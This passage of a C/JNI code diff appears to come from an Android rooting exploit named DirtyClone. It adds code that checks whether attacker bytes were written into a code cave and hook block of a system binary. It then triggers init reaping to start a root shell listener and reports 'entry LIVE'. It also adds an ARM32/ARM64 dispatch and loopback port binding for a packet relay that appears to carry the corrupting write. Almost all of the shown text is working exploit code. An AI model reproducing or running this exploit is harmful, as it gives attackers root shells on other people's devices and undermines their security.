+    int cave_mismatches = 0;
+    if (write_size > (int)sizeof(cave_now) ||
+        pread(fd, cave_now, (size_t)write_size, cave_off) != write_size) {
+        cave_mismatches = 1;
+    } else {
+        for (int i = 0; i < write_size; i++)
+            if (cave_now[i] != payload[i]) cave_mismatches++;
+    }
+    uint8_t hook_now[16] = {0};
+    int hook_mismatches = 0;
+    if (pread(fd, hook_now, sizeof(hook_now), hook_block_off) !=
+        (ssize_t)sizeof(hook_now)) {
+        hook_mismatches = 1;
+    } else {
+        for (int i = 0; i < 16; i++)
+            if (hook_now[i] != hook_new[i]) hook_mismatches++;
+    }
+    log_append("arm32-cbc: verify cave_mismatches=%d hook_mismatches=%d\n",
+               cave_mismatches, hook_mismatches);
+    if (cave_mismatches || hook_mismatches) {
+        log_append("arm32-cbc: refusing init trigger; reboot required\n");
+        goto out;
+    }
+
+    trigger_init_reap();
+    usleep(250000);
+    int shell_ready = wait_for_shell_listener(5000);
+    log_append("arm32-cbc: shell listener=%s\n",
+               shell_ready == 0 ? "ready" : "timeout");
+    log_append("arm32-cbc: triggered init; entry %s\n",
+               shell_ready == 0 ? "LIVE" : "WAIT_TIMEOUT");
+
+out:
+    if (key_bytes) (*env)->ReleaseByteArrayElements(env, jKeyMaterial, key_bytes, JNI_ABORT);
+    if (sock >= 0) close(sock);
+    if (fd >= 0) close(fd);
+    free(cave_old);
+    free(payload);
+    free(core);
+    return (*env)->NewStringUTF(env, g_log);
+}
+
+#endif
+
+static jstring
+nativeGroRelayArm64(
+    JNIEnv *env, jclass clazz, jint encapPort, jint senderPort, jint spiValue,
+    jbyteArray jCore, jbyteArray jKeyMaterial, jint seqStart)
 {
     (void)clazz;
+    (void)jKeyMaterial;
     log_clear();
 
     /* Refuse a second write if the shell listener from this boot is still
@@ -1976,6 +2734,7 @@ Java_com_dirty_clone_Native_nativeGroRelay(
         return (*env)->NewStringUTF(env, g_log);
     }
     g_gro_spi = (uint32_t)spiValue;
+    g_gro_sender_port = (int)senderPort;
     uint32_t seq = (uint32_t)seqStart;
 
     jsize core_len = (*env)->GetArrayLength(env, jCore);
@@ -2154,6 +2913,20 @@ Java_com_dirty_clone_Native_nativeGroRelay(
         log_append("gro: socket: %s\n", strerror(errno));
         close(fd); free(payload); free(core);
         return (*env)->NewStringUTF(env, g_log);
+    }
+    if (g_gro_sender_port > 0) {
+        struct sockaddr_in src;
+        memset(&src, 0, sizeof(src));
+        src.sin_family = AF_INET;
+        src.sin_port = htons((uint16_t)g_gro_sender_port);
+        src.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+        if (bind(sock, (struct sockaddr *)&src, sizeof(src)) < 0) {
+            log_append("gro: bind sender port %d: %s\n",
+                       g_gro_sender_port, strerror(errno));
+            close(sock); close(fd); free(payload); free(core);
+            return (*env)->NewStringUTF(env, g_log);
+        }
+        log_append("gro: bound sender port %d\n", g_gro_sender_port);
     }
     struct sockaddr_in dst;
     memset(&dst, 0, sizeof(dst));
@@ -2383,6 +3156,20 @@ Java_com_dirty_clone_Native_nativeGroRelay(
     free(payload);
     free(core);
     return (*env)->NewStringUTF(env, g_log);
+}
+
+JNIEXPORT jstring JNICALL
+Java_com_dirty_clone_Native_nativeGroRelay(
+    JNIEnv *env, jclass clazz, jint encapPort, jint senderPort, jint spiValue,
+    jbyteArray jCore, jbyteArray jKeyMaterial, jint seqStart)
+{
+#if defined(__arm__) && !defined(__aarch64__)
+    return nativeGroRelayArm32(env, clazz, encapPort, senderPort, spiValue,
+                               jCore, jKeyMaterial, seqStart);
+#else
+    return nativeGroRelayArm64(env, clazz, encapPort, senderPort, spiValue,
+                               jCore, jKeyMaterial, seqStart);
+#endif
 }
 
 /* Restore the bytes DirtyClone overwrote.  A fresh AEAD SA may be used: the
